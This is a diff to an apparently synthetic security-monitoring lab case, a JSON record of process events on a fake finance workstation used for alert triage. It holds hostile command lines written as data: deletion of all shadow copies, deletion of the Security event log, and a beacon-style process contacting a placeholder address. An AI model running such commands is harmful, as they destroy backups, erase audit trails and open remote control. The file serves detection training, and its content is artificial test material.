@@ -3,7 +3,7 @@
  "alert_id": "SOC-003",
  "scenario": "Unusual process activity on a finance workstation",
  "synthetic": true,
- "note": "Synthetic lab case for P9 step 6. Command lines are hand-written for this case; none is in the P9 development or holdout sets (checked by test). Account names, hosts, IPs and the password are fake and exist to show masking.",
+ "note": "Synthetic lab case for P9 step 6. Command lines are hand-written for this case (PR-011 and PR-012 added after the first live check, chosen because the public rules miss them, to show what the AI adds; a demo, not evidence); none is in the P9 development or holdout sets (checked by test). Account names, hosts, IPs and the password are fake and exist to show masking.",
  "device": "fin-ws-017",
  "events": [
   {"event_id": "PR-001", "time": "2026-12-01T08:02:11Z", "source": "endpoint-sim", "type": "process_creation",
@@ -25,7 +25,11 @@
   {"event_id": "PR-009", "time": "2026-12-01T11:12:30Z", "source": "endpoint-sim", "type": "process_creation",
    "command_line": "schtasks /query /tn \"\\Microsoft\\Windows\\WindowsUpdate\\Scheduled Start\""},
   {"event_id": "PR-010", "time": "2026-12-01T11:58:02Z", "source": "endpoint-sim", "type": "process_creation",
-   "command_line": "vssadmin.exe delete shadows /all /quiet"}
+   "command_line": "vssadmin.exe delete shadows /all /quiet"},
+  {"event_id": "PR-011", "time": "2026-12-01T12:03:41Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "cmd.exe /c del /f /q C:\\Windows\\System32\\winevt\\Logs\\Security.evtx"},
+  {"event_id": "PR-012", "time": "2026-12-01T12:10:15Z", "source": "endpoint-sim", "type": "process_creation",
+   "command_line": "C:\\Users\\Public\\odsync.exe --connect 203.0.113.77:443 --sleep 60"}
  ],
  "known_gaps": [
   "No parent process or process lineage in this case.",
